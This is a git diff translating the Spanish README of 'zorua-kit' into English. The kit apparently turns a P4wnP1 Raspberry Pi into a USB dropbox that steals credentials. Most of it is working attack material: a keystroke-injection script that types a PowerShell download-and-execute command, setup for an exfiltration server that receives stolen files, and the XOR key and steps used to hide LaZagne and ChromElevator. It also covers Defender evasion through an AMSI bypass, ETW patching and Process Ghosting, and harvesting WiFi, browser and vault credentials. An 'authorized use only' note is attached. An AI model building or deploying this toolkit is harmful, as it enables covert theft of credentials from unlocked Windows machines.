@@ -1,103 +1,106 @@
 # zorua-kit
 
-Toolkit de extraccion de credenciales para dropbox USB con P4wnP1 (Raspberry Pi Zero 2W).
-Uso autorizado: laboratorio, equipos propios, OSCP, CTF.
+> [Leer en español (README.es.md)](README.es.md)
+
+USB dropbox credential extraction toolkit for P4wnP1 (Raspberry Pi Zero 2W).
+Authorized use only: lab environments, own devices, OSCP, CTF.
 
 ---
 
-## Que hace
+## What it does
 
-Al enchufar la Pi a un PC Windows con sesion desbloqueada, ejecuta automaticamente un script PowerShell (via HID keyboard) que extrae credenciales de 6 fuentes distintas y las exfiltra a la Pi por HTTP. Todo en menos de 30 segundos, sin interaccion del usuario.
+When you plug the Pi into a Windows PC with an unlocked session, it automatically runs a PowerShell script (via HID keyboard emulation) that extracts credentials from 6 different sources and exfiltrates them to the Pi over HTTP. All in under 30 seconds, no user interaction required.
 
-### Vectores de extraccion
+### Extraction vectors
 
-| # | Vector | Que extrae | Requiere admin |
-|---|--------|-----------|----------------|
-| V1 | WiFi (netsh) | Claves WiFi guardadas en claro | No |
-| V2 | Credential Manager (cmdkey) | Destino + usuario (passwords via LaZagne) | No |
-| V3 | Vault DPAPI | Blobs DPAPI (descifrado offline con master keys) | No |
+| # | Vector | What it extracts | Requires admin |
+|---|--------|-----------------|----------------|
+| V1 | WiFi (netsh) | Saved WiFi passwords in cleartext | No |
+| V2 | Credential Manager (cmdkey) | Target + username (passwords via LaZagne) | No |
+| V3 | Vault DPAPI | DPAPI blobs (offline decryption with master keys) | No |
 | V4 | LaZagne (svcdata.exe) | Firefox, Credman passwords, OpenSSH, PuTTY, etc. | No |
 | V5 | ChromElevator (bcopts_x64.exe) | Brave, Chrome, Edge (App-Bound Encryption bypass) | No |
-| V6 | Resumen unificado | `<HOSTNAME>_resumen.txt` con todo formateado | - |
+| V6 | Unified summary | `<HOSTNAME>_resumen.txt` with everything formatted | - |
 
-### Evasion de Defender
+### Defender evasion
 
-| Componente | Tecnica |
-|------------|---------|
-| PowerShell (dropbox.ps1) | AMSI bypass (reflection `amsiInitFailed` ofuscado) |
-| LaZagne (svcdata.exe) | ETW bypass (`EtwEventWrite` parcheado a `ret`) + ejecucion efimera (descifrar XOR → escribir temp → ejecutar → borrar) |
-| ChromElevator (bcopts_x64.exe) | Process Ghosting (create temp → delete-pending → write PE → NtCreateSection → NtCreateProcessEx del section huerfano) |
+| Component | Technique |
+|-----------|-----------|
+| PowerShell (dropbox.ps1) | AMSI bypass (obfuscated `amsiInitFailed` reflection) |
+| LaZagne (svcdata.exe) | ETW bypass (`EtwEventWrite` patched to `ret`) + ephemeral execution (XOR decrypt → write temp → execute → delete) |
+| ChromElevator (bcopts_x64.exe) | Process Ghosting (create temp → delete-pending → write PE → NtCreateSection → NtCreateProcessEx from orphan section) |
 
-Defender detecta ambos exes (`Bearfoos.B!ml`, `Commando.B!ml` por ML; `PSWDump.MX!MTB` por firma). La exclusion de carpeta NO basta. Las tecnicas de evasion evitan que Defender vea la ejecucion en tiempo real.
+Defender detects both executables (`Bearfoos.B!ml`, `Commando.B!ml` via ML; `PSWDump.MX!MTB` via signature). Folder exclusions do NOT work against ML detection. The evasion techniques prevent Defender from seeing execution in real time.
 
 ---
 
-## Estructura del repo
+## Repository structure
 
 ```
 zorua-kit/
-  setup.ps1              Script de build + cifrado + despliegue (el que lanzas tu)
-  README.md              Este fichero
+  setup.ps1              Build + encrypt + deploy script (the one you run)
+  README.md              This file
+  README.es.md           Spanish version
   lazagne/
-    laZagne.py           Entry point de LaZagne
-    lazagne/             Paquete Python completo (con fixes)
+    laZagne.py           LaZagne entry point
+    lazagne/             Full Python package (with fixes)
   build/
-    svcdata.spec         Config PyInstaller (68+ hidden imports, --noconsole)
+    svcdata.spec         PyInstaller config (68+ hidden imports, --noconsole)
   deploy/
-    dropbox.ps1          Script HID que se ejecuta en la victima
+    dropbox.ps1          HID script executed on the target
   chromelevator/
-    README.md            Info de ChromElevator (exes NO estan en el repo)
+    README.md            ChromElevator info (executables NOT in the repo)
 ```
 
 ---
 
-## Requisitos previos
+## Prerequisites
 
-### En tu PC (donde compilas)
+### On your PC (where you compile)
 
-1. **Python 3.11+** (probado con 3.13) con pip
+1. **Python 3.11+** (tested with 3.13) with pip
 2. **PyInstaller**: `pip install pyinstaller`
 3. **pyasn1**: `pip install pyasn1`
-4. **Git** (para clonar el repo)
-5. **Defender**: necesitas "Permitir en dispositivo" para `svcdata.exe` la primera vez que compiles, o Defender lo borrara. Ve a Seguridad de Windows → Proteccion contra virus → Historial de proteccion → busca la deteccion → Permitir en dispositivo.
+4. **Git** (to clone the repo)
+5. **Defender**: you need to "Allow on device" for `svcdata.exe` the first time you compile, or Defender will delete it. Go to Windows Security → Virus & threat protection → Protection history → find the detection → Allow on device.
 
-### En la Raspberry Pi (P4wnP1)
+### On the Raspberry Pi (P4wnP1)
 
-La Pi necesita estar configurada ANTES de lanzar `setup.ps1`. Estos pasos se hacen una sola vez:
+The Pi must be configured BEFORE running `setup.ps1`. These steps are done once:
 
-#### 1. Instalar P4wnP1 ALOA
+#### 1. Install P4wnP1 ALOA
 
-Seguir las instrucciones oficiales: https://github.com/RoganDawes/P4wnP1_aloa
-La Pi necesita una SD con la imagen de P4wnP1 flasheada.
+Follow the official instructions: https://github.com/RoganDawes/P4wnP1_aloa
+The Pi needs an SD card with the P4wnP1 image flashed.
 
-#### 2. Configurar red USB
+#### 2. Configure USB networking
 
-P4wnP1 crea una interfaz ethernet por USB. La config por defecto es:
+P4wnP1 creates an ethernet interface over USB. Default config:
 - Pi: `172.16.0.1`
-- PC: recibe IP por DHCP del rango `172.16.0.0/24`
+- PC: gets IP via DHCP from `172.16.0.0/24` range
 
-Verificar con `ping 172.16.0.1` tras enchufar.
+Verify with `ping 172.16.0.1` after plugging in.
 
-#### 3. Crear usuario en la Pi
+#### 3. Create user on the Pi
 
 ```bash
-# Conectar por SSH (usuario por defecto: root/toor en P4wnP1)
+# Connect via SSH (default user: root/toor on P4wnP1)
 ssh root@172.16.0.1
 
-# Crear el usuario que usara el toolkit
+# Create the user the toolkit will use
 useradd -m -s /bin/bash zorua
 passwd zorua
-# Crear directorios
+# Create directories
 mkdir -p /home/zorua/loot
 chown -R zorua:zorua /home/zorua/loot
 ```
 
-> Si prefieres otro nombre de usuario, cambia `-PiUser` al lanzar setup.ps1.
+> If you prefer a different username, change `-PiUser` when running setup.ps1.
 
 #### 4. Upload server (`upload_server.py`)
 
-Este script Python recibe los ficheros exfiltrados por HTTP POST en el puerto 8080.
-Crear `/home/zorua/upload_server.py`:
+This Python script receives exfiltrated files via HTTP POST on port 8080.
+Create `/home/zorua/upload_server.py`:
 
 ```python
 #!/usr/bin/env python3
@@ -114,7 +117,7 @@ class Handler(http.server.BaseHTTPRequestHandler):
         path = os.path.join(UPLOAD_DIR, fname)
         with open(path, 'wb') as f:
             f.write(data)
-        # Copiar tambien a loot/
+        # Also copy to loot/
         loot = '/home/zorua/loot'
         os.makedirs(loot, exist_ok=True)
         with open(os.path.join(loot, fname), 'wb') as f:
@@ -127,10 +130,10 @@ class Handler(http.server.BaseHTTPRequestHandler):
 http.server.HTTPServer(('0.0.0.0', 8080), Handler).serve_forever()
 ```
 
-#### 5. File server (puerto 8081)
+#### 5. File server (port 8081)
 
-Sirve los binarios cifrados y el script para que la victima los descargue.
-Crear `/home/zorua/file_server.sh`:
+Serves encrypted binaries and the script for the target to download.
+Create `/home/zorua/file_server.sh`:
 
 ```bash
 #!/bin/bash
@@ -142,9 +145,9 @@ python3 -m http.server 8081
 chmod +x /home/zorua/file_server.sh
 ```
 
-#### 6. Servicios systemd (arranque automatico)
+#### 6. Systemd services (auto-start on boot)
 
-Crear `/etc/systemd/system/loot-upload.service`:
+Create `/etc/systemd/system/loot-upload.service`:
 
 ```ini
 [Unit]
@@ -162,7 +165,7 @@ RestartSec=3
 WantedBy=multi-user.target
 ```
 
-Crear `/etc/systemd/system/loot-fileserver.service`:
+Create `/etc/systemd/system/loot-fileserver.service`:
 
 ```ini
 [Unit]
@@ -187,21 +190,21 @@ systemctl enable loot-upload loot-fileserver
 systemctl start loot-upload loot-fileserver
 ```
 
-Verificar:
+Verify:
 ```bash
-curl -s http://localhost:8080  # deberia dar 405 (Method Not Allowed, solo POST)
-curl -s http://localhost:8081  # listado de /home/zorua/loot/
+curl -s http://localhost:8080  # should return 405 (Method Not Allowed, POST only)
+curl -s http://localhost:8081  # directory listing of /home/zorua/loot/
 ```
 
-#### 7. ChromElevator (binario aparte)
+#### 7. ChromElevator (separate binary)
 
-ChromElevator (xaitax v0.20.0) NO esta en el repo porque Defender lo detecta incluso como fichero .exe comprimido.
+ChromElevator (xaitax v0.20.0) is NOT in the repo because Defender detects it even as a compressed .exe file.
 
-Necesitas:
-1. Compilar desde fuente: https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption
-   - Visual Studio 2019+ con SDK Windows 19041
-   - Compilar en Release x64
-2. Cifrar XOR con la misma clave que LaZagne:
+You need to:
+1. Compile from source: https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption
+   - Visual Studio 2019+ with Windows SDK 19041
+   - Compile in Release x64
+2. XOR encrypt with the same key as LaZagne:
    ```powershell
    $key = [byte[]]@(0x4D,0x53,0x42,0x43,0x4F,0x50,0x54,0x53)
    $raw = [System.IO.File]::ReadAllBytes("bcopts_x64.exe")
@@ -209,93 +212,93 @@ Necesitas:
    for ($i = 0; $i -lt $raw.Length; $i++) { $enc[$i] = $raw[$i] -bxor $key[$i % $key.Length] }
    [System.IO.File]::WriteAllBytes("bcopts.bin", $enc)
    ```
-3. Subir `bcopts.bin` a la Pi en `/home/zorua/loot/`
+3. Upload `bcopts.bin` to the Pi at `/home/zorua/loot/`
 
-#### 8. Configurar P4wnP1 (HID + Reflexes)
+#### 8. Configure P4wnP1 (HID + Reflexes)
 
-Desde la web de P4wnP1 (`http://172.16.0.1:8000`):
+From the P4wnP1 web interface (`http://172.16.0.1:8000`):
 
-**HIDScript** — crear `dropbox_auto.js`:
+**HIDScript** — create `dropbox_auto.js`:
 ```javascript
-// Espera a que el PC reconozca el teclado USB
+// Wait for the PC to recognize the USB keyboard
 delay(3000);
 
-// Abrir Run dialog
+// Open Run dialog
 press("GUI r");
 delay(500);
 
-// Ejecutar PowerShell con el payload
+// Execute PowerShell with the payload
 type("powershell -ep bypass -w min -c \"IEX((New-Object Net.WebClient).DownloadString('http://172.16.0.1:8081/dropbox.ps1'))\"");
 delay(200);
 press("ENTER");
 ```
 
-**Reflex** — en el Reflex set `startup`:
+**Reflex** — in the `startup` Reflex set:
 - Trigger: `device finishes booting`
 - Action: `run HIDScript dropbox_auto.js`
 
-**Loadout** — el loadout de arranque debe usar:
+**Loadout** — the boot loadout must use:
 - USB: HID keyboard + RNDIS ethernet
-- Network: DHCP server en la interfaz USB
+- Network: DHCP server on USB interface
 - Reflex set: `startup`
 
 ---
 
-## Uso: compilar y desplegar
+## Usage: build and deploy
 
-### Opcion A: setup.ps1 (automatico)
+### Option A: setup.ps1 (automated)
 
 ```powershell
 git clone https://github.com/DBarrado16/zorua-kit.git
 cd zorua-kit
 
-# Todo de un tiron: compilar + cifrar + subir a Pi
+# All in one shot: compile + encrypt + upload to Pi
 .\setup.ps1
 
-# O con parametros personalizados:
+# Or with custom parameters:
 .\setup.ps1 -PiHost "172.16.0.1" -PiUser "zorua" -PiLootDir "/home/zorua/loot"
 
-# Solo compilar y cifrar (sin subir):
+# Compile and encrypt only (no upload):
 .\setup.ps1 -SkipUpload
 
-# Solo subir (ya tienes el .bin compilado):
+# Upload only (you already have the .bin):
 .\setup.ps1 -SkipCompile
 ```
 
-El script hace:
-1. Quita el debug logging de mozilla.py (si lo tiene)
-2. Compila LaZagne con PyInstaller (`--noconsole`, 68+ hidden imports)
-3. Cifra XOR el exe → `svcdata.bin`
-4. Actualiza las rutas en dropbox.ps1 (reemplaza `/home/doro/` por `/home/zorua/`)
-5. Sube `svcdata.bin` y `dropbox.ps1` a la Pi por HTTP
-6. Mueve los ficheros a `/home/zorua/loot/` via SSH
+The script does:
+1. Removes debug logging from mozilla.py (if present)
+2. Compiles LaZagne with PyInstaller (`--noconsole`, 68+ hidden imports)
+3. XOR encrypts the exe → `svcdata.bin`
+4. Updates paths in dropbox.ps1 (replaces `/home/doro/` with `/home/zorua/`)
+5. Uploads `svcdata.bin` and `dropbox.ps1` to the Pi via HTTP
+6. Moves files to `/home/zorua/loot/` via SSH
 
-### Opcion B: manual (paso a paso)
+### Option B: manual (step by step)
 
-Ver la seccion "Compilar LaZagne a exe" y "Cifrar XOR y subir a la Pi" mas abajo.
+See "Compile LaZagne to exe" and "XOR encrypt and upload to Pi" sections below.
 
 ---
 
-## Compilar LaZagne a exe (manual)
+## Compile LaZagne to exe (manual)
 
 ```powershell
 cd zorua-kit
 
-# Crear venv e instalar dependencias
+# Create venv and install dependencies
 python -m venv lazagne\venv
 .\lazagne\venv\Scripts\Activate.ps1
 pip install pyinstaller pyasn1 pywin32
 
-# Compilar
+# Compile
 cd build
 pyinstaller --clean --noconfirm svcdata.spec
 
-# El exe sale en build/dist/svcdata.exe (~13 MB)
+# Output: build/dist/svcdata.exe (~13 MB)
 ```
 
-## Cifrar XOR (manual)
+## XOR encrypt (manual)
 
-Clave: `MSBCOPTS` = `0x4D,0x53,0x42,0x43,0x4F,0x50,0x54,0x53`
+Key: `MSBCOPTS` = `0x4D,0x53,0x42,0x43,0x4F,0x50,0x54,0x53`
 
 ```powershell
 $key = [byte[]]@(0x4D,0x53,0x42,0x43,0x4F,0x50,0x54,0x53)
@@ -305,103 +308,103 @@ for ($i = 0; $i -lt $raw.Length; $i++) { $enc[$i] = $raw[$i] -bxor $key[$i % $ke
 [System.IO.File]::WriteAllBytes("svcdata.bin", $enc)
 ```
 
-## Subir a la Pi (manual)
+## Upload to Pi (manual)
 
 ```powershell
-# Por HTTP (la Pi debe tener upload_server.py corriendo)
+# Via HTTP (Pi must have upload_server.py running)
 Invoke-RestMethod -Uri "http://172.16.0.1:8080/upload" -Method Post -InFile "svcdata.bin" -ContentType "application/octet-stream" -Headers @{"X-Filename"="svcdata.bin"}
 
-# Mover en la Pi
+# Move on the Pi
 ssh zorua@172.16.0.1 "cp /tmp/uploads/svcdata.bin /home/zorua/loot/svcdata.bin"
 ```
 
 ---
 
-## Fixes sobre LaZagne upstream
+## Fixes over upstream LaZagne
 
-### 1. AES-256-CBC para Firefox 128+
-**Fichero**: `lazagne/lazagne/softwares/browsers/mozilla.py`
+### 1. AES-256-CBC for Firefox 128+
+**File**: `lazagne/lazagne/softwares/browsers/mozilla.py`
 
-Firefox 128+ cifra logins.json con AES-256-CBC (OID `2.16.840.1.101.3.4.1.42`) en vez de 3DES-CBC. key4.db produce keys de 32 bytes.
+Firefox 128+ encrypts logins.json with AES-256-CBC (OID `2.16.840.1.101.3.4.1.42`) instead of 3DES-CBC. key4.db produces 32-byte keys.
 
-- `get_key()`: itera TODAS las filas de nssPrivate (Firefox guarda la key vieja 3DES Y la nueva AES), filtra por CKA_ID, yield sin truncar
-- `decrypt()`: detecta AES vs 3DES por `len(iv)==16`, usa `AESModeOfOperationCBC(key[:32], iv)`
-- `remove_padding()`: validacion PKCS#7 robustificada
+- `get_key()`: iterates ALL nssPrivate rows (Firefox stores both old 3DES key AND new AES key), filters by CKA_ID, yields without truncating
+- `decrypt()`: detects AES vs 3DES by `len(iv)==16`, uses `AESModeOfOperationCBC(key[:32], iv)`
+- `remove_padding()`: hardened PKCS#7 validation
 
-### 2. Import directo de Mozilla
-**Fichero**: `lazagne/lazagne/softwares/browsers/firefox_browsers.py`
+### 2. Direct Mozilla import
+**File**: `lazagne/lazagne/softwares/browsers/firefox_browsers.py`
 
-Cambiado `soft_import` (que usa `importlib.import_module()`) por import directo. PyInstaller no puede trazar imports dinamicos, asi que sin esto Firefox NO entra en el exe compilado.
+Changed `soft_import` (which uses `importlib.import_module()`) to direct import. PyInstaller cannot trace dynamic imports, so without this Firefox does NOT get included in the compiled exe.
 
-### 3. MD4 fallback para Python 3.13
-**Fichero**: `lazagne/lazagne/config/DPAPI/masterkey.py`
+### 3. MD4 fallback for Python 3.13
+**File**: `lazagne/lazagne/config/DPAPI/masterkey.py`
 
-Python 3.13 / OpenSSL 3.x eliminaron MD4 de hashlib. Funcion `_md4(data)` implementa MD4 puro en Python (RFC 1320) como fallback.
+Python 3.13 / OpenSSL 3.x removed MD4 from hashlib. `_md4(data)` function implements pure Python MD4 (RFC 1320) as fallback.
 
-### 4. Debug logging (desarrollo)
-**Fichero**: `lazagne/lazagne/softwares/browsers/mozilla.py`
+### 4. Debug logging (development only)
+**File**: `lazagne/lazagne/softwares/browsers/mozilla.py`
 
-`_dbg_log()` escribe a `%TEMP%\moz_debug.log`. Solo para diagnosticar problemas en el exe compilado. **setup.ps1 lo quita automaticamente antes de compilar**. Si compilas manual, borralo tu.
+`_dbg_log()` writes to `%TEMP%\moz_debug.log`. Only for diagnosing issues in the compiled exe. **setup.ps1 removes it automatically before compiling**. If you compile manually, delete it yourself.
 
 ---
 
-## Infraestructura en la Pi
+## Pi infrastructure
 
 ```
 /home/zorua/
-  upload_server.py       Recibe ficheros POST en :8080
+  upload_server.py       Receives files via POST on :8080
   loot/
-    dropbox.ps1          Script PowerShell (6 vectores)
-    svcdata.bin          LaZagne exe cifrado XOR
-    bcopts.bin           ChromElevator exe cifrado XOR
-    <HOSTNAME>_*.txt     Loot exfiltrado (un prefijo por PC)
-    <HOSTNAME>_resumen.txt  Resumen formateado con todo
+    dropbox.ps1          PowerShell script (6 vectors)
+    svcdata.bin          LaZagne exe XOR encrypted
+    bcopts.bin           ChromElevator exe XOR encrypted
+    <HOSTNAME>_*.txt     Exfiltrated loot (one prefix per PC)
+    <HOSTNAME>_resumen.txt  Formatted summary with everything
 
-Servicios systemd:
+Systemd services:
   loot-upload.service    → upload_server.py :8080 (Restart=always)
   loot-fileserver.service → python3 -m http.server 8081 (Restart=always)
 ```
 
 ---
 
-## Como funciona (flujo completo)
+## How it works (full flow)
 
-1. **Enchufas la Pi** a un PC Windows con sesion desbloqueada
-2. P4wnP1 arranca → Reflex `device finishes booting` → lanza HIDScript
-3. HIDScript simula teclado: `Win+R` → `powershell -ep bypass -w min -c "IEX(...)"`
-4. PowerShell descarga `dropbox.ps1` de `http://172.16.0.1:8081/dropbox.ps1`
-5. dropbox.ps1 ejecuta los 6 vectores en secuencia:
-   - V1: `netsh wlan export` (WiFi en claro)
+1. **Plug the Pi** into a Windows PC with an unlocked session
+2. P4wnP1 boots → Reflex `device finishes booting` → launches HIDScript
+3. HIDScript emulates keyboard: `Win+R` → `powershell -ep bypass -w min -c "IEX(...)"`
+4. PowerShell downloads `dropbox.ps1` from `http://172.16.0.1:8081/dropbox.ps1`
+5. dropbox.ps1 runs the 6 vectors in sequence:
+   - V1: `netsh wlan export` (WiFi in cleartext)
    - V2: `cmdkey /list` + `vaultcmd` (Credman + Vault)
-   - V3: Blobs DPAPI del Vault
-   - V4: Descifra `svcdata.bin` XOR → escribe exe temp → parchea ETW → ejecuta → parsea JSON → borra exe
-   - V5: Descifra `bcopts.bin` XOR → Process Ghosting → ChromElevator extrae Brave/Chrome/Edge → parsea JSON
-   - V6: Genera `<HOSTNAME>_resumen.txt` con todo formateado
-6. Cada resultado se sube por HTTP POST a la Pi (puerto 8080)
-7. Deduplicacion por SHA256: si enchufas otra vez sin cambios, genera `_resumen_nochange.txt`
-8. **Desenchufas la Pi**. Todo el loot esta en `/home/zorua/loot/`
+   - V3: DPAPI Vault blobs
+   - V4: XOR decrypt `svcdata.bin` → write temp exe → patch ETW → execute → parse JSON → delete exe
+   - V5: XOR decrypt `bcopts.bin` → Process Ghosting → ChromElevator extracts Brave/Chrome/Edge → parse JSON
+   - V6: Generates `<HOSTNAME>_resumen.txt` with everything formatted
+6. Each result is uploaded via HTTP POST to the Pi (port 8080)
+7. SHA256 deduplication: plugging in again with no changes generates `_resumen_nochange.txt`
+8. **Unplug the Pi**. All loot is in `/home/zorua/loot/`
 
 ---
 
 ## Troubleshooting
 
-| Problema | Solucion |
-|----------|----------|
-| `svcdata.exe` no se genera | Revisa que tienes Python, PyInstaller y pyasn1 instalados |
-| Defender borra el exe al compilar | Seguridad de Windows → Historial → Permitir en dispositivo |
-| La Pi no responde en 172.16.0.1 | Revisa que el driver RNDIS esta instalado (Windows deberia ponerlo solo) |
-| Upload falla (HTTP timeout) | Verifica `systemctl status loot-upload` en la Pi |
-| SSH no conecta | Key auth puede fallar; usa password o HTTP |
-| Firefox no aparece en el output | Asegurate de que el exe se compilo con los hidden imports (usa svcdata.spec) |
-| ChromElevator no extrae datos | Necesita `--kill` para cerrar navegadores con SQLite bloqueada |
-| LaZagne da crash MD4 | Normal en DPAPI; el fallback MD4 lo maneja. Los otros modulos siguen |
-| Resumen sale vacio | Revisa que `svcdata.bin` y `bcopts.bin` estan en `/home/zorua/loot/` |
+| Problem | Solution |
+|---------|----------|
+| `svcdata.exe` not generated | Check you have Python, PyInstaller and pyasn1 installed |
+| Defender deletes the exe on compile | Windows Security → Protection history → Allow on device |
+| Pi not responding at 172.16.0.1 | Check RNDIS driver is installed (Windows should do it automatically) |
+| Upload fails (HTTP timeout) | Verify `systemctl status loot-upload` on the Pi |
+| SSH won't connect | Key auth may fail; use password or HTTP |
+| Firefox missing from output | Make sure exe was compiled with hidden imports (use svcdata.spec) |
+| ChromElevator returns no data | Needs `--kill` to close browsers with locked SQLite |
+| LaZagne MD4 crash | Normal for DPAPI; MD4 fallback handles it. Other modules continue |
+| Summary is empty | Check that `svcdata.bin` and `bcopts.bin` are in `/home/zorua/loot/` |
 
 ---
 
-## Notas de seguridad
+## Security notes
 
-- **Uso autorizado**: laboratorio propio, OSCP, CTF. No usar contra sistemas sin permiso explicito.
-- **Defender**: las tecnicas de evasion son para entornos de lab. En un pentest real, consulta las reglas de engagement.
-- **Credenciales de lab**: las passwords que extrae son de tus propios equipos de prueba. No almacenes credenciales reales de terceros.
-- **Clave XOR**: `MSBCOPTS` no es cifrado fuerte, solo ofuscacion para evitar firmas estaticas en disco.
+- **Authorized use only**: own lab, OSCP, CTF. Do not use against systems without explicit permission.
+- **Defender**: evasion techniques are for lab environments. In a real pentest, check the rules of engagement.
+- **Lab credentials**: extracted passwords are from your own test machines. Do not store real third-party credentials.
+- **XOR key**: `MSBCOPTS` is not strong encryption, just obfuscation to avoid static signatures on disk.
